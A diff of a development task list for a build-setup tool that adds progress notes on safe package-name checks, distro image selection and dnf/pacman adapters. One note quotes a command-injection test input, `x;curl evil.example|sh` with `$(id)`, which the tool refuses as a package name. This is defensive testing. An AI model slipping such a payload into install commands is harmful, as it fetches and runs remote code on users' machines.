@@ -23,8 +23,9 @@
 - [recompt/launch.py](../../recompt/launch.py) :: Launch command resolver
 - [recompt/deps.py](../../recompt/deps.py) :: Install proposals
 - [recompt/pkgmgr/](../../recompt/pkgmgr/) :: apt, dnf, pacman, brew,
-  winget, toolchain table, rustup / Go-archive installers, `resolve.py`
-  (system needs to packages by file lookup)
+  winget, toolchain table, rustup / Go-archive installers, `names.py`
+  (safe package-name check), `resolve.py` (system needs to packages by
+  file lookup)
 - [recompt/configure_errors.py](../../recompt/configure_errors.py) ::
   Reads missing dependencies from configure output
 - [recompt/proc.py](../../recompt/proc.py) :: Cross-OS process start, time
@@ -624,7 +625,7 @@
   manual installs (PRD amendment and tech design of 2026-11-26) [18/0]
   - Do this story before 10.0: 10.x tests and benchmarks the finished
     behaviour. 9.14 is confirmed after 11.15.
-  - [ ] 11.1 Write tests, then make every install command safe: a
+  - [X] 11.1 Write tests, then make every install command safe: a
     safe-name check (`^[A-Za-z0-9][A-Za-z0-9+._:-]*$`, optional version
     suffix where the manager allows it) for package names from CI,
     Dockerfile, README and resolver; refused names listed; every
@@ -635,7 +636,20 @@
     on whitespace and stop at `;`, so these cases also go through the
     LLM `ExtractedPackage.name` and resolver inputs, not only the
     parsers [verify: auto-test]
-  - [ ] 11.2 Add the new and changed models: `SystemNeed`,
+    → `pkgmgr/names.py` check; CI/Dockerfile refused names become a
+      warning note, apt refuses them into `report-only` (covers today's
+      README path); 332 passed, 0 failed [live] (2026-11-26)
+    → preview of a folder whose CI line has `x;curl evil.example|sh`,
+      a backtick and `$(id)`: all four refused in a note, apt list only
+      safe names [live] (2026-11-26)
+    → `ExtractedPackage` (11.2/11.10) and resolver output (11.9) do not
+      exist yet; those subtasks must pass their names through
+      `is_safe_name` (2026-11-26)
+    → review fix: a version suffix reaches only a manager whose install
+      command takes it (apt `=`; dnf and pacman none), others go to
+      `report-only`; 421 passed [simulated: no package index fetched]
+      (2026-11-29)
+  - [X] 11.2 Add the new and changed models: `SystemNeed`,
     `ResolvedNeed`, `ProposedPackage`, `Requirement.manager`,
     `Finding.system_needs`, `BuildPlan.system_needs`,
     `DetectContext.distro` / `.pkg_manager` (with defaults, so the
@@ -644,7 +658,10 @@
     `InstallProposal.manager` values `dnf` / `pacman`, `PlanNote.kind`
     value `hint` (`Step.needs_confirm` is removed in 11.12)
     [verify: code-only]
-  - [ ] 11.3 Write tests, then change image selection: the design's
+    → models added with defaults; `InstallProposal.packages` stays
+      `list[str]` until 11.12 switches it to `ProposedPackage`; suite
+      332 passed (2026-11-26)
+  - [X] 11.3 Write tests, then change image selection: the design's
     os-release table (Ubuntu, Pop!_OS, Mint, Debian, Kali via
     `ID_LIKE`, Fedora, Nobara, Arch, Manjaro, unknown) returning image,
     distribution, manager and whether the family matches the host;
@@ -654,7 +671,17 @@
     existing Kali test with `DEBIAN_CODENAME` stays (that row is checked
     first) and a new case, Kali without a Debian codename, maps to
     `ubuntu:latest` [verify: auto-test]
-  - [ ] 11.4 Write tests, then add the `dnf` and `pacman` adapters and
+    → `image_for` returns `ImageChoice`; the runner checks the image with
+      `image inspect`, pulls only when missing, falls back within the
+      family, else exit 3; 347 passed [live] (2026-11-26)
+    → this host maps to ubuntu:noble; Podman container tests 2 passed;
+      real `fedora:99` pull failed and fell back to `fedora:latest` with a
+      warning [live] (2026-11-26)
+    → review fix: RHEL, CentOS, Rocky, Alma and Oracle Linux take the
+      Ubuntu LTS row with the warning, Nobara still maps to Fedora; 403
+      passed; real ubuntu/fedora/arch os-release unchanged [live];
+      enterprise rows [simulated: no such image here] (2026-11-29)
+  - [X] 11.4 Write tests, then add the `dnf` and `pacman` adapters and
     rework `apt` as command templates (`base_setup`, `install`,
     `index_update`, `search_files`, `search_capability`, `check_name`,
     `owner_of`) with output parsers tested on the recorded output from
@@ -662,19 +689,46 @@
     `dnf` and `pacman` columns in the toolchain table; `deps.py` picks
     the adapter by manager; `ContainerRunner` base setup by manager
     [verify: auto-test]
-  - [ ] 11.5 Write tests, then extend `ContainerRunner.capture(argv, *,
+    → `pkgmgr/linux.py` (adapter shape, `PathQuery`, shared proposal),
+      `apt.py`, `dnf.py`, `pacman.py`; parsers tested on output re-recorded
+      in real containers (the earlier smoke output was not saved);
+      383 passed [live] (2026-11-26)
+    → adapters' own commands in ubuntu:noble, fedora:latest (dnf5) and
+      archlinux:latest: base setup, index update, searches for libudev.h,
+      libudev.pc and lrelease, capabilities, install and owner_of all
+      work; every toolchain name exists after fixing Fedora's
+      `nodejs-npm` [live] (2026-11-26)
+    → found: the design's dnf `--arch … provides` form fails on dnf5 and
+      queries need multiarch folders; design table corrected (2026-11-26)
+    → review fixes: rpm "not owned" line and dpkg `diversion by` /
+      `local diversion` lines no longer read as owners, an empty query
+      list runs no search; parsers checked on real fedora:latest and
+      ubuntu:noble output; 398 passed [live] (2026-11-29)
+    → added tests: path patterns with `+`/`-` match under GNU grep ERE
+      and Perl regex, dnf's default query format is why `--queryformat`
+      is passed, pipeline passes the build manager to the planner and
+      the proposal; 421 passed [live] (2026-11-29)
+  - [X] 11.5 Write tests, then extend `ContainerRunner.capture(argv, *,
     root=False, timeout)`: root user option, `proc.run_process` with a
     time limit, timeout -> `StepTimeoutError`, Ctrl-C ->
     `CancelledError`, both removing the container; `index_update`
     streams its output after a line naming the download and its rough
     size; every `capture` command (resolver, index update, host library
     check, configure loop) is written to the run log [verify: auto-test]
+    → `capture` runs through `proc.run_process` (new optional separate
+      stderr), default limit 120 s, `INDEX_TIMEOUT` 600 s for the
+      resolver; adapters carry the index size for the notice; 393 passed
+      [live] (2026-11-26)
+    → real Podman container: stdout and stderr apart, build user in
+      `/src`, root in `/`, notice then streamed lines, a 3 s limit raised
+      `StepTimeoutError` and no container was left, every command logged
+      [live] (2026-11-26)
   - [ ] 11.6 Add container smoke tests (marker `container`), one per
     manager: start the real image, run `base_setup`, `index_update`,
     search `libudev.pc`, `libudev.h` and `lrelease`, `install` the
     picked package, `owner_of` a file it installed; record time and
     index size [verify: docker]
-  - [ ] 11.7 Write tests, then keep package-manager tags through
+  - [X] 11.7 Write tests, then keep package-manager tags through
     detection and planning: `parse_install` returns the manager and
     reads `apt`/`apt-get`, `dnf`/`yum`, `pacman -S`, `apk add`, `brew`,
     `choco`/`winget`; requirements merge on (tool, manager); packages
@@ -682,6 +736,15 @@
     detectors no longer emit the CI install line as a Step (the planner
     already drops install steps today) (`ci_common.py`, `dockerfile.py`,
     `github_actions.py`, `gitlab_ci.py`, `planner.py`) [verify: auto-test]
+    → `build_plan(manager=…)` gets the build manager from the pipeline
+      and turns other managers' packages into one `hint` note per
+      manager; 415 passed [live] (2026-11-29)
+    → preview of a CI project with an apt line: apt image installs the
+      packages, a Fedora image lists them only in a `hint` note [live]
+      (2026-11-29)
+    → a CI step containing `${{ … }}` is skipped whole, so an expression
+      never becomes a package name (review finding 6 does not occur
+      through the detector) (2026-11-29)
   - [ ] 11.8 Write tests, then extract system needs in `cfamily`:
     `pkg_check_modules` / `pkg_search_module`, Meson `dependency()`
     (built-in names skipped), `find_package` with the project's own Find
